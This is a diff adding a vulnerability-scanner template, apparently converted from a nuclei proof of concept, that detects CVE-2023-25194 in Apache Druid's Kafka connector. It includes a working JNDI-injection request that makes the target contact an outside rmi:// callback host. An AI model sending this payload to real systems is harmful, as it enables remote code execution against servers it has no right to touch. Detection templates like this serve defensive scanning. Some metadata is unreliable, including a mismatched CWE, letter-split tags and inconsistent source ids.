@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-7769'
+Name: 'Apache Druid Kafka Connect - Remote Code Execution'
+CVEId: 'CVE-2023-25194'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/druid/indexer/v1/sampler?for=connect'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+          "type":"kafka",
+          "spec":{
+              "type":"kafka",
+              "ioConfig":{
+                  "type":"kafka",
+                  "consumerProperties":{
+                      "bootstrap.servers":"127.0.0.1:6666",
+                      "sasl.mechanism":"SCRAM-SHA-256",
+                      "security.protocol":"SASL_SSL",
+                      "sasl.jaas.config":"com.sun.security.auth.module.JndiLoginModule required user.provider.url=\"rmi://{{interactsh-url}}:6666/test\" useFirstPass=\"true\" serviceName=\"x\" debug=\"true\" group.provider.url=\"xxx\";"
+                  },
+                  "topic":"test",
+                  "useEarliestOffset":true,
+                  "inputFormat":{
+                      "type":"regex",
+                      "pattern":"([\\s\\S]*)",
+                      "listDelimiter":"56616469-6de2-9da4-efb8-8f416e6e6965",
+                      "columns":[
+                          "raw"
+                      ]
+                  }
+              },
+              "dataSchema":{
+                  "dataSource":"sample",
+                  "timestampSpec":{
+                      "column":"!!!_no_such_column_!!!",
+                      "missingValue":"1970-01-01T00:00:00Z"
+                  },
+                  "dimensionsSpec":{
+      
+                  },
+                  "granularitySpec":{
+                      "rollup":false
+                  }
+              },
+              "tuningConfig":{
+                  "type":"kafka"
+              }
+          },
+          "samplerConfig":{
+              "numRows":500,
+              "timeoutMs":15000
+          }
+      }
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      dns
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      RecordSupplier
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      400
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Druid Kafka Connect - Remote Code Execution
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19489），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：p,a,c,k,e,t,s,t
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-19489）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=119489
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Druid Kafka Connect - Remote Code Execution
+    Description: |
+      【语料描述】Apache Druid Kafka Connect - Remote Code Execution
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19489），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：p,a,c,k,e,t,s,t
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-19489）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Apache Druid Kafka Connect - Remote Code Execution
+    Description: |
+      [Corpus] Apache Druid Kafka Connect - Remote Code Execution (xsssql aid-19489). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: p,a,c,k,e,t,s,t.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
